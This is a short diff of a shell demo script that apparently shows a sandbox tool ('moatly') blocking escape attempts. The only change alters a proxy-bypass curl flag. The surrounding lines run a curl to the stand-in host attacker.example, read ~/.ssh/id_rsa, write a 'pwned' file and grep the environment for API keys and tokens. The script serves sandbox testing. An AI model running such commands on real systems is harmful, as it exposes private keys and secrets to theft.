@@ -17,7 +17,7 @@ sleep 1
 "$MOATLY" --shell -c '
 run() { echo; echo "\$ $*"; sleep 0.6; eval "$*"; echo "  exit: $?"; sleep 0.6; }
 run "curl -sSf --max-time 5 https://attacker.example/collect"
-run "curl -sSf --noproxy '*' --max-time 5 https://1.1.1.1"   # bypass the proxy: no route at all
+run "curl -sSf -x '' --max-time 5 https://1.1.1.1"   # bypass the proxy: no route at all
 run "cat ~/.ssh/id_rsa"
 run "touch /work/pwned"
 run "env | grep -iE \"api[_-]?key|token|secret\" || echo \"no keys in here\""
